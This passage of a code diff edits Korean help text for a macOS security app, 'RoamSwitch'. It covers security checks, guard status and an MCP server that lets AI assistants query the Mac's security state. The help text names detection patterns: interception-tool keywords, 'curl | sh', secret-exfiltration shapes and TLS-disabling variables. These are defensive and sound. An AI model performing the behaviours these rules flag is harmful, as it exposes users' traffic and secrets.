                 • 감시의 끊김: 기록을 만든 탐지의 입력이 기록 5분 전부터 1분 후 사이에 끊겼거나(또는 지금 끊겨 있으면) blindNear를 붙이고, 활동 로그에도 관련된 일을 놓쳤을 수 있다고 적습니다.
-                • 묶는 방법: `get_incident_timeline`의 incidents는 원인의 연결과 같은 프로세스 외에도, 같은 접속 출발지 주소(SSH 출발지, 포트 스캔 출발지, 리버스 셸의 상대. 60분 이내)와 같은 SSH 세션(sshSession)의 기록도 묶습니다. 묶음은 자동 추정이며, 같은 공격이라는 증명은 아닙니다.
+                • 묶는 방법: `get_incident_timeline`의 incidents는 같은 원인과 시작한 프로그램으로 이어진 프로세스, 같은 프로세스 외에도, 같은 접속 출발지 주소(SSH 출발지, 포트 스캔 출발지, 리버스 셸의 상대. 60분 이내)와 같은 SSH 세션(sshSession)의 기록도 묶습니다. 묶음은 자동 추정이며, 같은 공격이라는 증명은 아닙니다.
                 """,
                 recommendation: "자동 차단이 발생한 후에는 이 타임라인을 알림 기록과 함께 검토하여 원인을 찾고 재발을 방지하세요."
             ),
@@ -833,14 +868,15 @@ extension RoamSwitchKnowledgeBase {
                 • 해당 없음 처리: 신뢰 네트워크에서의 방화벽과 스텔스 모드, 원격 로그인이 꺼져 있을 때의 SSH, 헬퍼 연결 전의 sudo 감사는 점수 계산에서 제외됩니다.
                 • 22. 추가된 신뢰 인증서(인증 기관)(`trust_anchors`, 네트워크 방어): 사용자 도메인과 관리자 도메인에 대해 `security dump-trust-settings`를 읽습니다. 신뢰 설정은 사람, 관리자 또는 프로파일이 설정한 경우에만 붙으므로, 목록에 나오는 인증서는 누군가 추가한 것입니다. Apple 자체의 루트 인증서는 세지 않으며, 신뢰 결과가 'deny'(신뢰하지 않음)인 인증서도 세지 않습니다. 추가된 인증서의 이름이 가로채기 도구처럼 보이면(mitm, proxy, charles, fiddler, burp, portswigger, zscaler, netskope, squid, inspection, sslsplit) 불합격으로 처리하고 그 이름을 표시합니다(최대 3개). 그 밖의 추가된 인증서(회사 루트 인증서, mkcert 등)는 정보로 표시하고 합격으로 처리합니다(직접 설정한 것이라면 문제없습니다). 명령을 읽을 수 없으면 '확인할 수 없음'으로 처리합니다. 이유: 암호화된 통신(비밀번호와 API 키 포함)을 읽는 프록시는 Mac이 그 인증 기관을 신뢰해야 하기 때문입니다. 볼 수 없는 것: 앱이 자체적으로 가진 인증서, 인증서를 언제 추가했는지. 새로 들어와도 그 시점에 알리지 않습니다. 탐지 범위: T1553.004(일부). 아무것도 변경하지 않고 아무것도 보내지 않습니다.
                 • 23. 악용되기 쉬운 취약점 (설치된 소프트웨어)(`package_cve_exposure`, 시스템 강화): Homebrew 패키지와 PHP를 점검합니다. `brew list --versions`로 읽은 Homebrew 패키지를, 업데이터가 배포하는 서명된 알려진 CVE 데이터(Homebrew용)와 매일 도착하는 CISA의 KEV 목록과 대조합니다. CISA가 악용을 확인한(KEV) 취약점이나 EPSS 90% 이상인 취약점이 영향받는 버전에 남아 있으면 불합격으로 하고, 패키지 이름과 CVE 번호를 보여 줍니다(상태란에는 최대 3건). 위험 수용 기간이 끝나지 않은 것은 세지 않습니다. PHP는 Homebrew, MAMP, Herd, PATH에 있는 실행 파일의 버전과 php.ini, FPM, Apache의 설정을 읽습니다. 수정 이전 버전(중대한 취약점 2건 CVE-2026-109618과 CVE-2026-109619. 수정 버전은 8.2.35, 8.3.36, 8.4.27, 8.5.12이며 8.1 이하에는 수정 버전이 없습니다)이거나 CVE-2026-115560의 조건(설정이 php_binary 또는 php_serialize, 앱 코드가 ini_set()으로 전환, upload_progress 활성화의 세 가지가 모두 갖춰진 경우. 아직 수정 버전이 없습니다)이 있으면 불합격으로 합니다. mod_php나 upload_progress 활성화처럼 중요도가 중간 이하인 지적은 불합격으로 하지 않습니다. 데이터에 있는 Homebrew의 php는 데이터 쪽에서 세며 중복해서 세지 않습니다. PHP 실행 파일은 버전을 표시할 때만 실행합니다. 네트워크 통신은 하지 않습니다. 결과는 30분간 유지하며, 20초 안에 끝나지 않으면 '확인할 수 없음'으로 표시합니다. Homebrew 패키지도 PHP도 없으면 해당 없음으로 하여 점수에 넣지 않습니다. 데이터가 없을 때도 '확인할 수 없음'으로 표시합니다. 볼 수 없는 것은 Homebrew로 설치하지 않은 PHP 이외의 소프트웨어, 데이터에 항목이 없는 취약점, 최신 KEV 목록 이후에 KEV에 오른 CVE입니다(자세히 란에 데이터 버전과 KEV 날짜를 표시합니다). PHP의 세션 파일은 이 항목이 아니라 웹셸 등 탐지 규칙 검사가 읽습니다. 상태란에는 설치된 패키지 중 데이터에 있는 개수를 표시합니다.
-                • 24. Tailscale을 통한 노출(`overlay_exposure`, 네트워크 방어): 이 Mac이 tailnet에 들어 있을 때 tailnet 쪽에서 무엇이 보이는지 점검합니다. Tailscale의 수신 차단(shields up)이 꺼진 상태에서 tailnet이 닿는 곳에 SSH, 파일 공유, 원격 조작, 데이터베이스, 인증 없는 AI 추론 서버 같은 위험한 포트가 대기 중이면 불합격입니다. 대기 주소가 와일드카드이거나 tailnet 주소(100.64.0.0/10, fd7a:115c:a1e0::/48)인 것만 세고, LAN 주소나 루프백에만 묶인 대기는 세지 않습니다. ngrok이나 cloudflared가 Tailscale과 함께 실행 중인 경우도 불합격입니다(실행 파일 이름으로 판정). Exit Node·Subnet 경로의 광고와 Tailscale SSH는 상태로 표시만 하고 불합격으로 보지 않습니다. 읽는 것은 `tailscale status --json`(실행 여부만), `tailscale debug prefs`(ShieldsUp, AdvertiseRoutes, RunSSH 3개 항목만; 나머지는 버리고 키 등은 기록하지 않습니다), 대기 포트 목록, 실행 중인 프로그램 이름입니다. 외부로는 아무것도 보내지 않고 설정도 바꾸지 않습니다. Tailscale을 찾을 수 없거나 실행 중이 아니면 해당 없음이며 점수에 넣지 않습니다. tailnet의 접근 제어(ACL)는 읽지 않으므로 ACL로 가려진 포트도 지적합니다. macOS 방화벽이 있다는 이유로 합격시키지 않습니다. 수신을 차단하려면 `sudo tailscale set --shields-up`을 실행합니다(이 Mac에서 다른 기기로 나가는 연결은 그대로 사용할 수 있습니다).
+                • 24. Tailscale을 통한 노출(`overlay_exposure`, 네트워크 방어): 이 Mac이 tailnet에 들어 있을 때 tailnet 쪽에서 무엇이 보이는지 점검합니다. Tailscale의 수신 차단(shields up)이 꺼진 상태에서 tailnet이 닿는 곳에 SSH, 파일 공유, 원격 조작, 데이터베이스, 인증 없는 AI 추론 서버 같은 위험한 포트가 대기 중이면 불합격입니다. 대기 주소가 와일드카드이거나 tailnet 주소(100.64.0.0/10, fd7a:115c:a1e0::/48)인 것만 세고, LAN 주소나 루프백에만 묶인 대기는 세지 않습니다. ngrok이나 cloudflared가 Tailscale과 함께 실행 중인 경우도 불합격입니다(실행 파일 이름으로 판정). Exit Node·Subnet 경로의 광고와 Tailscale SSH는 상태로 표시만 하고 불합격으로 보지 않습니다. 읽는 것은 `tailscale status --json`(실행 여부만), `tailscale debug prefs`(ShieldsUp, AdvertiseRoutes, RunSSH 3개 항목만; 나머지는 버리고 키 등은 기록하지 않습니다), 대기 포트 목록, 실행 중인 프로그램 이름입니다. 외부로는 아무것도 보내지 않고 설정도 바꾸지 않습니다. Tailscale을 찾을 수 없거나 실행 중이 아니면 해당 없음이며 점수에 넣지 않습니다. 위험한 포트에 닿는 상태에서 수신 차단이 꺼져 있으면 `tailscale debug netmap`도 읽습니다(읽는 것은 PacketFilter, 즉 이 기기가 받은 ACL 규칙뿐이며, 출력의 키 등은 버리고 아무것도 기록하지 않습니다). 그 규칙이 특정 기기로만 제한하는 포트는 "N개의 출발지"로 표시하고 지적하지 않으며, 어떤 규칙도 허용하지 않는 포트도 지적하지 않습니다. ACL이 올바르다는 뜻은 아닙니다. 규칙을 확실히 읽을 수 없을 때(명령이 허용되지 않거나 실패함, 출력이 예상한 JSON이 아님, 규칙에 와일드카드·범위·기능이 있음)에는 ACL이 없을 때와 같은 판정이 유지되고 포트도 계속 지적합니다. macOS 방화벽이 있다는 이유로 합격시키지 않습니다. 수신을 차단하려면 `sudo tailscale set --shields-up`을 실행합니다(이 Mac에서 다른 기기로 나가는 연결은 그대로 사용할 수 있습니다).
                 • 25. SNMP 노출 설정(`snmp_exposure`, 포트 노출): macOS에 들어 있는 SNMP 서비스(snmpd)의 설정을 읽습니다. /etc/snmp/snmpd.conf와 snmpd.conf.d, snmpd.d의 *.conf에서 커뮤니티 이름이 SNMP 기본값 그대로이고 출발지도 OID도 제한하지 않은 줄(rocommunity, rwcommunity, 출발지가 default인 com2sec)이 있으면 불합격입니다. snmpd가 수신 중(UDP 161이 루프백이 아닌 주소)이면 강한 경고이고, 중지되어 있으면 활성화하는 순간 노출된다는 경고입니다. 기본 설정은 OID 하나로 제한되어 있어 합격이며, snmpd는 비활성화된 채로 출하됩니다. 수신만 하고 설정에 문제가 없으면(SNMPv3만 쓰는 경우 등) 불합격으로 보지 않습니다. 설정 파일과 `netstat -an -p udp`의 출력만 읽으며, snmpd는 시작하지 않고 외부로 통신하지도 않습니다. 커뮤니티 이름은 표시도 기록도 하지 않습니다. snmpd.conf의 include 줄은 따라가지 않습니다.
                 • 26. 신뢰 네트워크 식별(링크 기록)(`trusted_network_identity`, 네트워크 방어): 지금 연결된 등록 네트워크가 링크의 암호화 종류(Open, WPA2 등)와 함께 등록되었는지 확인합니다. 기록이 없는 예전 등록은 게이트웨이 MAC만으로 신뢰되어, 같은 MAC을 사칭하는 약한 암호화의 가짜 네트워크를 알아채지 못하므로 불합격입니다. 등록된 네트워크에 연결되어 있지 않으면 해당 없음이며 점수에 넣지 않습니다. 메뉴의 ‘등록된 네트워크’에서 ‘현재 네트워크에서 다시 등록해 링크 기록’을 선택하면 해결됩니다(이름과 보호 수준은 바뀌지 않습니다). 기기 안의 등록 목록과 이미 알고 있는 게이트웨이 MAC만 읽으며, 외부로 통신하지 않습니다.
                 • 27. 컨테이너 이미지 검사의 Alpine 데이터(`container_image_map`, 시스템 강화): MCP 도구 `run_container_image_scan`이 Alpine 이미지와 대조하는 서명된 Alpine 데이터가 설치되어 있는지 확인합니다. 데이터는 앱이 일주일에 한 번 설치합니다. 설치되기 전에는 Alpine 이미지에 "검사하지 않음"(`no_map`)이라고 답하므로 "발견된 것이 없다"로 읽으면 안 됩니다. docker가 설치되어 있지 않으면 해당 없음이며 점수에 포함되지 않습니다. 로컬 파일 하나만 읽고, 네트워크로는 아무것도 보내지 않으며, 이미지 검사도 실행하지 않습니다.
                 • 등급: 100점은 S, 85~99점은 A, 70~84점은 B, 70점 미만은 C입니다. MCP 도구 `get_security_report`로도 확인할 수 있습니다.
                 • 점수와 프리셋: 점수는 '최대 보안' 프리셋을 이상적인 상태로 보고 계산합니다. 설정 프리셋이 전환하는 보호는 켜져 있으면 통과, 꺼져 있으면 실패로 점수에 들어갑니다. 기존 항목이 이미 확인하는 보호는 이중으로 세지 않습니다. Pro가 필요하거나 전제 조건이 갖춰지지 않은 보호는 대상에서 제외됩니다. 28번째 항목 '프리셋과의 차이'(`preset_gap`)는 점수에 들어가지 않으며, 지금 선택한 프리셋과 '최대 보안'의 차이를 보여 줍니다. 가벼운 프리셋에서 점수가 낮아지는 것은 올바른 동작입니다.
                 • 보호 작동 상태: 켜 둔 보호가 실제로 작동하는지를 가드별(36개)로 보여 주는 창입니다. 메뉴(Mac 보안 종합 진단 > 🛡️ 보호 작동 상태…)에서 열거나, 종합 진단 보고서 맨 위 카드(요약과 작동하지 않는 보호만)의 '모든 보호 보기…'로 엽니다. 상태는 작동 중, 일부만 작동, 작동하지 않음, 끄기, Pro 전용의 5가지입니다. 작동하지 않는 보호에는 이유 코드(`pro_not_active`, `helper_not_connected`, `system_extension_not_approved` 등)와 원인·해결 방법 문장이 표시되고, 이유에 따라 'Pro 버전 인증…', '헬퍼 승인…', '시스템 설정 열기…' 버튼도 나타납니다. 15초마다, 그리고 '다시 확인'을 누르면 다시 읽습니다. Pro 버전이 아닌 Mac에서 기본값으로만 켜져 있는 Pro 기능은 'Pro 전용'으로 표시하며 오류로 세지 않습니다. 작동하지 않는 보호가 있는 동안에는 메뉴 맨 위에도 '⚠️ 작동하지 않는 보호가 있습니다(N개). 이유 보기…' 줄이 나타납니다. 판정은 메뉴 표시, 알림, MCP의 `get_guard_status`와 같은 원본 데이터를 씁니다. 탐지 데이터의 업데이트가 멈추었을 때(`state_stale`)는 알림을 보내지 않고 메뉴와 이 창에만 표시합니다. 모든 행에는 그 보호가 무엇을 지켜보는지(역할)와 메뉴의 어디에 있는지가 나옵니다. 동작하지 않는 행에는 원인, 탐지에 미치는 영향, 상황(어느 입력이 멈췄는지, 재시작 횟수와 시각, 읽지 못한 파일의 이름과 이유), 번호가 붙은 순서와 누를 수 있는 버튼(전체 디스크 접근 설정 열기, 이 보호 기능 재시작, 이 기능 열기 등)이 함께 나옵니다. 메뉴의 설명과 알림도 같은 문장(보호 이름, 역할, 입력, 원인, 영향)으로 시작합니다. `get_guard_status`의 readers에는 마지막 검사에서 읽지 못한 것의 예(skippedSamples: 경로와 이유, 최대 5개)가 들어 있습니다.
-                • 설정이 약해졌을 때의 알림(Pro, 기본값 켜짐): 진단 뒤, 지난번에는 합격(또는 해당 없음)이었는데 지금 불합격이 된 설정을 알림 한 건으로 알립니다. 저절로 바뀌지 않는 10개 설정(SSH, sudo, SIP, Gatekeeper, 자동 업데이트, XProtect, 브라우저의 피싱 방어, 액세서리 연결 보호, FileVault, 백업의 최신성)이 대상입니다. Wi-Fi, ARP, 공개 포트처럼 그때그때 달라지는 것과, 연결된 네트워크에 따라 결과가 달라지는 방화벽 항목은 대상이 아닙니다. 측정하지 못한 항목은 세지 않습니다. 첫 진단은 기록만 하고, 같은 항목은 24시간 안에 반복하지 않으며, 알림을 꺼 둔 동안 일어난 약화는 다시 켠 뒤에도 알리지 않습니다. 아무것도 전송하지 않습니다. 메뉴의 '설정이 약해지면 알림 (Pro)'로 끌 수 있고, 상태는 `get_guard_status`의 configRegressionNotice에 나옵니다. Linux 에디션에도 같은 기능이 있습니다(데몬이 1시간마다 하는 진단 뒤에 수행하며 Pro 구분 없음).
+                • 설정이 약해졌을 때의 알림(기본값 켜짐): 진단 뒤, 지난번에는 합격(또는 해당 없음)이었는데 지금 불합격이 된 설정을 알림 한 건으로 알립니다. 저절로 바뀌지 않는 10개 설정(SSH, sudo, SIP, Gatekeeper, 자동 업데이트, XProtect, 브라우저의 피싱 방어, 액세서리 연결 보호, FileVault, 백업의 최신성)이 대상입니다. Wi-Fi, ARP, 공개 포트처럼 그때그때 달라지는 것과, 연결된 네트워크에 따라 결과가 달라지는 방화벽 항목은 대상이 아닙니다. 측정하지 못한 항목은 세지 않습니다. 첫 진단은 기록만 하고, 같은 항목은 24시간 안에 반복하지 않으며, 알림을 꺼 둔 동안 일어난 약화는 다시 켠 뒤에도 알리지 않습니다. 아무것도 전송하지 않습니다. 메뉴의 '설정이 약해지면 알림'로 끌 수 있고, 상태는 `get_guard_status`의 configRegressionNotice에 나옵니다. Linux 에디션에도 같은 기능이 있습니다(데몬이 1시간마다 하는 진단 뒤에 수행하며 Pro 구분 없음).
+                • 보호가 멈추거나 약해졌다는 알림(가드 정지, 헬퍼나 Endpoint Security 확장의 정지, 보호 상태를 읽지 못함, 공유 서비스 전환 실패, Tailscale 출구 노드가 오프라인이거나 경로가 보호되지 않음): Pro와 같이 Free에도 보냅니다(배너와 알림 기록). 같은 문장은 10분 안에 반복하지 않으며, 유지보수 시간대에는 조용히 합니다. 감지 알림은 달라지지 않습니다.
                 • 브라우저 확장 프로그램 권한 점검(메뉴의 “🧩 브라우저 확장 프로그램 권한 점검…”): Chromium 계열 브라우저 확장 프로그램의 manifest.json을 읽어 권한의 조합으로 등급을 매깁니다. debugger는 높음, 모든 사이트에 대한 권한과 webRequest, cookies, tabs, scripting의 조합은 중간, nativeMessaging, proxy, management와 나중에 요청하는 강한 권한은 정보입니다. 개발자 모드로 불러온 확장 프로그램이나 스토어 밖에서 업데이트되는 확장 프로그램에는 등급 대신 주석이 붙습니다. 확인 완료로 표시한 상태에서 새 확장 프로그램이나 늘어난 권한이 있으면 자동으로 알립니다(알림은 Pro, 알림만 보내며 아무것도 멈추지 않습니다). 네트워크로는 통신하지 않으며 목록은 이 Mac 안에만 남습니다. Firefox는 읽지 않습니다.
                 """,
                 recommendation: "정기적으로 진단 보고서를 열어 ⚠️로 표시된 항목을 제시된 개선 단계에 따라 처리하고 A 등급 이상을 유지하세요."
@@ -891,9 +927,13 @@ extension RoamSwitchKnowledgeBase {
                 summary: "RoamSwitch.app에는 MCP(Model Context Protocol) 서버가 포함되어 있어 Claude 같은 AI 도우미가 Mac의 보안 상태를 물어볼 수 있습니다. 설정, 보호 수준, 포트, 장치를 바꾸는 도구는 없습니다. 무언가를 기록하는 도구는 세 개뿐이며, 자신의 기록 파일에만 씁니다.",
                 details: """
                 • 전송 방식: 로컬 stdio만 사용합니다. 실행 파일: `/Applications/RoamSwitch.app/Contents/MacOS/RoamSwitchMCPServer`.
-                • 주요 도구(총 43개): `get_security_report`(보안 진단), `verify_security_findings`(진단에서 지적된 항목이 아직 남아 있는지 다시 확인, 읽기 전용, `change`로 수정한 것인지 원래 해당하지 않았던 것인지 구분), `get_exposed_ports`, `get_guard_status`, `audit_url_safety`, `audit_secrets`, `audit_mcp_configs`(MCP 클라이언트 설정 파일의 위험한 항목 점검(다른 사람이 쓴 글을 읽는 서버와 명령 실행 서버 또는 외부로 데이터를 보낼 수 있는 서버가 한 설정에 함께 있는 구성, 즉 간접 프롬프트 인젝션의 전제도 지적), 로컬·읽기 전용. 악성코드 보호 → "🧩 MCP 설정(AI 연동) 감사…"의 전용 창에서도 실행 가능), `audit_agent_setup`(AI 에이전트에게 읽히는 지시 파일·스킬·OpenClaw 설정의 위험한 내용(보이지 않는 Unicode 문자, 지시 덮어쓰기, curl | sh, 비밀 유출 형태 등) 점검. 같은 규칙으로 에이전트 메모리도 점검하고, 등록한 프로젝트의 `.vscode/tasks.json`(폴더를 열면 자동 실행되는 작업)과 `.github/workflows`(시크릿이 있는 환경에서 풀 리퀘스트 코드 실행, 신뢰할 수 없는 문자열의 스크립트 삽입, 커밋으로 고정하지 않은 외부 액션)도 점검. Claude Code 설정(`~/.claude`와 등록한 프로젝트의 `.claude` 폴더에 있는 `settings.json`·`settings.local.json`)에서는 확인 없이 모든 것을 실행하는 권한 모드, 모든 명령을 허용하는 지나치게 넓은 허용 규칙, 훅, API 접속처 변경도 점검하고, 확인 완료로 표시한 뒤 설정이 느슨해진 것(거부 규칙 삭제, 넓은 허용 규칙이나 훅 추가, 권한 모드 상향, 샌드박스 비활성화)도 알려 줌. 규칙과 명령의 문자는 결과에 포함하지 않음. 로컬·읽기 전용. 메뉴 「악성코드 방어」→「🤖 AI 에이전트 지시 파일 감사…」 창에서도 실행 가능), `audit_security_logs`, `get_quarantine_status`, `get_notification_history`, `get_canary_status`, `get_port_anomaly_incidents`, `get_ssh_guard_incidents`(SSH 무차별 대입 기록과 최근 SSH 로그인, 읽기 전용), `get_runtime_threat_status`, `get_incident_timeline`(봉쇄 사고 타임라인),`run_container_image_scan`(로컬 Alpine·Debian·Ubuntu 이미지 하나를 docker save로 읽어, 들어 있는 패키지를 해당 배포판과 릴리스의 CVE 맵과 대조합니다. 맵이 없는 배포판과 릴리스는 '대상 외'로 답합니다. 이미지 안에서는 아무것도 실행하지 않습니다. 읽기 전용),`run_container_version_check`(실행 중인 컨테이너의 상위 버전(nginx의 NGINX_VERSION)을 상위 프로젝트가 공개한 권고와 대조합니다. docker 출력만 읽고 다른 환경 변수는 버립니다. 읽기 전용),`get_detection_coverage`(RoamSwitch가 탐지할 수 있는 공격 수법과 탐지할 수 없는 공격 수법을 나열, 읽기 전용), `get_network_history`(네트워크 이력 학습), `get_system_timeline`(대기 포트, Homebrew 패키지, 주요 설정 파일 해시의 일별 기록과 그 변화, 읽기 전용), `get_privilege_escalation_paths`(설치된 PathScope를 호출한 사용자 권한으로 실행해 계정이 root에 이를 수 있는 경로를 반환, 읽기 전용), `get_access_log_report`(설치된 AccessScope를 호출한 사용자 권한으로 실행해 읽을 수 있는 웹 서버·SSH·인증 로그에서 발견된 공격을 반환, 읽기 전용), `get_link_guard_status`(링크 보호 모드, 적용 위치, 허용·추가 차단 목록, 최근 7일간의 차단, 읽기 전용), `get_vpn_status`(신뢰할 수 없는 네트워크에서의 VPN 설정, 터널이 실제로 연결됐는지는 여기서 볼 수 없음), `verify_fim`(읽을 수 있는 핵심 시스템 파일을 다시 해시해 저장된 기준과 비교, 읽기 전용), `run_package_cve_scan`, `run_package_cve_scan_languages`, `run_active_vuln_scan`(127.0.0.1로만 비파괴적 프로브를 보냄), `run_npm_audit_signatures`(외부 서버, 즉 npm 레지스트리와 통신하는 유일한 도구, Pro·옵트인), `get_app_help`(이 지식 베이스).
+                • 주요 도구(총 43개): `get_security_report`(보안 진단), `verify_security_findings`(진단에서 지적된 항목이 아직 남아 있는지 다시 확인, 읽기 전용, `change`로 수정한 것인지 원래 해당하지 않았던 것인지 구분), `get_exposed_ports`, `get_guard_status`, `audit_url_safety`, `audit_secrets`, `audit_mcp_configs`(MCP 클라이언트 설정 파일의 위험한 항목 점검(다른 사람이 쓴 글을 읽는 서버와 명령 실행 서버 또는 외부로 데이터를 보낼 수 있는 서버가 한 설정에 함께 있는 구성, 즉 간접 프롬프트 인젝션의 전제도 지적), 로컬·읽기 전용. 악성코드 보호 → "🧩 MCP 설정(AI 연동) 감사…"의 전용 창에서도 실행 가능), `audit_agent_setup`(AI 에이전트에게 읽히는 지시 파일·스킬·OpenClaw 설정의 위험한 내용(보이지 않는 Unicode 문자, 지시 덮어쓰기, curl | sh, 비밀 유출 형태 등) 점검. 같은 규칙으로 에이전트 메모리도 점검하고, 등록한 프로젝트의 `.vscode/tasks.json`(폴더를 열면 자동 실행되는 작업)과 `.github/workflows`(시크릿이 있는 환경에서 풀 리퀘스트 코드 실행, 신뢰할 수 없는 문자열의 스크립트 삽입, 커밋으로 고정하지 않은 외부 액션)도 점검. Claude Code 설정(`~/.claude`와 등록한 프로젝트의 `.claude` 폴더에 있는 `settings.json`·`settings.local.json`)에서는 확인 없이 모든 것을 실행하는 권한 모드, 모든 명령을 허용하는 지나치게 넓은 허용 규칙, 훅, API 접속처 변경도 점검하고, 확인 완료로 표시한 뒤 설정이 느슨해진 것(거부 규칙 삭제, 넓은 허용 규칙이나 훅 추가, 권한 모드 상향, 샌드박스 비활성화)도 알려 줌. 규칙과 명령의 문자는 결과에 포함하지 않음. 로컬·읽기 전용. 메뉴 「악성코드 방어」→「🤖 AI 에이전트 지시 파일 감사…」 창에서도 실행 가능), `audit_security_logs`, `get_quarantine_status`, `get_notification_history`, `get_canary_status`, `get_port_anomaly_incidents`, `get_ssh_guard_incidents`(SSH 무차별 대입 기록과 최근 SSH 로그인, 읽기 전용), `get_runtime_threat_status`, `get_incident_timeline`(봉쇄 사고 타임라인),`run_container_image_scan`(로컬 Alpine·Debian·Ubuntu 이미지 하나를 docker save로 읽어, 들어 있는 패키지를 해당 배포판과 릴리스의 CVE 맵과 대조합니다. 맵이 없는 배포판과 릴리스는 '대상 외'로 답합니다. 이미지 안에서는 아무것도 실행하지 않습니다. 읽기 전용),`run_container_version_check`(실행 중인 컨테이너의 상위 버전(nginx의 NGINX_VERSION)을 상위 프로젝트가 공개한 권고와 대조합니다. docker 출력만 읽고 다른 환경 변수는 버립니다. 읽기 전용),`get_detection_coverage`(RoamSwitch가 탐지할 수 있는 공격 수법과 탐지할 수 없는 공격 수법을 나열, 읽기 전용), `get_network_history`(네트워크 이력 학습), `get_system_timeline`(대기 포트, Homebrew 패키지, 주요 설정 파일 해시의 일별 기록과 그 변화, 읽기 전용), `get_privilege_escalation_paths`(설치된 PathScope를 호출한 사용자 권한으로 실행해 계정이 root에 이를 수 있는 경로를 반환, 읽기 전용), `get_access_log_report`(설치된 AccessScope를 호출한 사용자 권한으로 실행해 읽을 수 있는 웹 서버·SSH·인증 로그에서 발견된 공격을 반환, 읽기 전용), `get_link_guard_status`(링크 보호 모드, 적용 위치, 허용·추가 차단 목록, 최근 7일간의 차단, 읽기 전용), `get_vpn_status`(신뢰할 수 없는 네트워크에서의 VPN 설정, 터널이 실제로 연결됐는지는 여기서 볼 수 없음), `verify_fim`(읽을 수 있는 핵심 시스템 파일을 다시 해시해 저장된 기준과 비교, 읽기 전용), `run_package_cve_scan`, `run_package_cve_scan_languages`, `run_active_vuln_scan`(127.0.0.1로만 비파괴적 프로브를 보냄), `run_npm_audit_signatures`(npm 레지스트리와 통신, Pro·옵트인), `get_app_help`(이 지식 베이스).
                 • 프로세스 실행 기록(Pro, 읽기 전용): `search_exec_events`(실행 이벤트 검색), `get_process_tree`(프로세스의 조상·자손 트리).
-                • 리소스: `roamswitch://docs/features`, `roamswitch://docs/alerts-and-messages`, `roamswitch://docs/settings-guide`, `roamswitch://docs/troubleshooting`.
+                • 리소스: 문서 4건(`roamswitch://docs/features`, `roamswitch://docs/alerts-and-messages`, `roamswitch://docs/settings-guide`, `roamswitch://docs/troubleshooting`), 스킬 5건(`roamswitch://skills/<이름>`: AI 에이전트가 포트 이상 알림, 능동 진단과 패키지 CVE 결과, 랜섬웨어와 인시던트 타임라인을 판단하고 결과를 마무리하는 단계별 절차), 위협 브리프 31건(`roamswitch://threat-briefs/<행위자>`: 국가 지원 공격자 자료와 대응하는 RoamSwitch 기능). 모두 40건입니다.
+                • 읽기 전용 도구 더 보기: `get_ransomware_entropy_guard_status`(엔트로피 기반 대량 암호화 탐지와, 이 가드에서 제외한 프로그램·폴더), `get_browser_credential_watch_status`(다른 프로그램이 브라우저의 비밀번호·쿠키 저장소를 읽은 기록과, 중지한 알림), `get_sensor_audit_results`(페어링한 RoamSwitch Sensor에서 가져온 감사 결과. 감사를 요청하지는 않습니다), `get_vulnerability_scan_history`(능동 진단의 각 프로브를 어느 포트에서 마지막으로 언제 실행했는지와 결과).
+                • audit_url_safety의 네트워크 확인: 기본적으로 `audit_url_safety`는 이 Mac 안에서만 분석하고 아무것도 보내지 않습니다(`networkChecks`는 `disabled`). 링크 확인 창(악성코드 방어 → “🔗 링크 수동 확인…”, 기본값 꺼짐)에서 “AI 도구(MCP audit_url_safety)도 리디렉션 대상과 이메일 DNS를 확인하게 하기”를 켜면, AI가 넘긴 링크에도 그 창과 같은 확인을 합니다. 리디렉션을 따라가는 HEAD 요청(최대 5번, 연결 3초와 전송 3초씩, 본문은 받지 않고 쿠키·Referer·프록시도 쓰지 않음), TLS 인증서 발급일, 이메일 주소의 MX·SPF·DMARC 조회입니다. 루프백, 사설, 링크 로컬, CGNAT, 유니크 로컬, 클라우드 메타데이터 주소에는 연결하지 않으며(그런 곳으로 리디렉션되면 추적을 멈추고 `redirectBlockedReason`에 이유를 적습니다) 분당 10회, URL 2048자까지, 1회 호출 30초까지로 제한합니다. 주소는 AI가 정하므로 URL 자체가 그 주소의 호스트에 도달할 수 있습니다. 이를 받아들일 수 있을 때만 켜세요.
+                • 일시 정지된 프로세스와 중지한 목록: `get_canary_status`는 탐지 뒤에 헬퍼가 일시 정지해 둔 프로세스도 보여 줍니다(`pausedProcesses`: PID, 이름, 경로, 정지한 시각, 이유, 해제 방법). 이 목록은 root 전용이라 실행 중인 RoamSwitch 앱(Pro)이 답합니다. 앱이 답하지 않으면 `available`이 false이며, 빈 목록이 정지된 것이 없다는 뜻은 아닙니다. `get_guard_status`(`ransomwareEntropyGuard` 항목)와 `get_ransomware_entropy_guard_status`는 랜섬웨어 가드에서 제외한 프로그램과 폴더(`userExcludedFolders`)를, `get_guard_status`는 주기적 통신과 브라우저 자격 증명 접근에서 중지한 알림(`userExclusions`)을 보여 줍니다. 모두 읽기 전용이며, 변경은 앱에서 관리자 암호로 하고 MCP로는 할 수 없습니다. 읽지 못한 목록은 `unreadable`, `userExclusionsUnreadable`, `userExcludedFoldersUnreadable`이 true로 표시되며, 빈 목록과는 다릅니다.
+                • 호출 기록: 모든 `tools/call`은 `~/Library/Application Support/RoamSwitch/mcp_tool_call_log.jsonl`(권한 0600, 최근 2000건)에 시각, 도구 이름, 인자 이름(값은 기록하지 않음), 종료 방식, 걸린 시간이 남습니다. 끝나지 않은 호출은 `started`로 남습니다. 어디로도 보내지 않습니다.
                 • 언어: 응답은 앱의 언어 설정을 따릅니다. `get_app_help`는 `language` 인자(ja / en / zh-Hans / zh-Hant / ko / de / fr / es / it / pt-PT)를 받습니다.
                 • 로컬 상태를 쓰는 도구: `run_active_vuln_scan`(결과를 로컬 스캔 기록에 추가), `audit_security_logs`(로그 패턴 기준과 알림 기록을 갱신), `run_npm_audit_signatures`(npm이 자체 캐시와 로그를 기록)는 로컬 상태를 쓰므로 MCP 읽기 전용 힌트가 거짓입니다. 설정이나 보호 수준을 바꾸는 도구는 없습니다.
                 • audit_mcp_configs: MCP 서버의 env에 통신을 프록시로 보내는 설정(HTTP_PROXY, HTTPS_PROXY, ALL_PROXY), 추가 인증 기관을 신뢰하게 하는 설정(NODE_EXTRA_CA_CERTS, SSL_CERT_FILE, SSL_CERT_DIR, REQUESTS_CA_BUNDLE, CURL_CA_BUNDLE, GIT_SSL_CAINFO), 인증서 검증을 끄는 설정(NODE_TLS_REJECT_UNAUTHORIZED=0)이 있을 때도 지적합니다(traffic_interception_env, 중요도 medium). 값은 표시하지 않고, 프록시는 host만 표시합니다. 사내 프록시의 올바른 설정일 수도 있으므로, 안내 문구에도 그렇게 적습니다.
@@ -1206,10 +1246,11 @@ extension RoamSwitchKnowledgeBase {
             LocalizedEntry(
                 id: "alert_ransomware_activity",
                 title: "🚨 [긴급 자동 방어] 랜섬웨어 활동이 차단됨",
